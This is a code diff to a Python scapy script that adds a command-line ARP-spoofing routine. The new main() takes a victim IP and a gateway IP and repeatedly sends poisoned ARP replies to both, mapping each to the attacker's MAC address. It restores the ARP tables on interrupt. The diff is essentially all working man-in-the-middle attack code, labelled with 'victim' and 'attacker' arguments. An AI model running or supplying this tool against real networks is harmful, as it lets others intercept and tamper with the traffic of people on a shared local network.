@@ -1,5 +1,6 @@
 from scapy.all import *
 from scapy.layers.l2 import ARP, Ether
+import argparse
 import time
 
 def listen_arp_request() -> PacketList:
@@ -56,24 +57,40 @@ def restore(victim_ip: str, victim_mac: str, gateway_ip: str, gateway_mac: str, 
 
 
 def main():
-    
-    print()
+
+    # For running commands in the command line
+    arg_parser = argparse.ArgumentParser()
+    arg_parser.add_argument("victim_ip", help = "Victim's IP address")
+    arg_parser.add_argument("gateway_ip", help = "Gateway's IP address")
+    arg_parser.add_argument("-i", "--iface", default = "eth0", help = "Attacker's interface")
+    arg_parser.add_argument("--interval", type = float, default = 3.0, help = "Sending frequency of poisoned packets")
+    args = arg_parser.parse_args()
+
+    attacker_mac = get_if_hwaddr(args.iface)
+    victim_mac = get_mac(args.victim_ip, args.iface)
+    gateway_mac = get_mac(args.gateway_ip, args.iface)
+
+    if not victim_mac or not gateway_mac:
+        print("MAC addresses cannot be retrieved")
+        return
+
+    print(f"Attacker MAC address: {attacker_mac}")
+    print(f"Victim ARP table mapping: {args.victim_ip} -> {victim_mac}")
+    print(f"Gateway ARP table mapping: {args.gateway_ip} -> {gateway_mac}")
 
     getting_traffic = True
-    mac_address = "00:11:22:33:44:55"
 
-    while getting_traffic:
+    try:
+        while getting_traffic:
 
-        pkts = listen_arp_request()
-
-        if not pkts:
-            continue
-
-        pkt = pkts[0]
-
-        inspect_arp_packet(pkt)
-
+            spoof(args.victim_ip, victim_mac, args.gateway_ip, attacker_mac, args.iface)
+            spoof(args.gateway_ip, gateway_mac, args.victim_ip, attacker_mac, args.iface)
+            time.sleep(args.interval)
+    except KeyboardInterrupt:
+        print("ARP spoofing stopped")
         getting_traffic = False
+    finally:
+        restore(args.victim_ip, victim_mac, args.gateway_ip, gateway_mac, args.iface)
 
 if __name__ == "__main__":
     main()
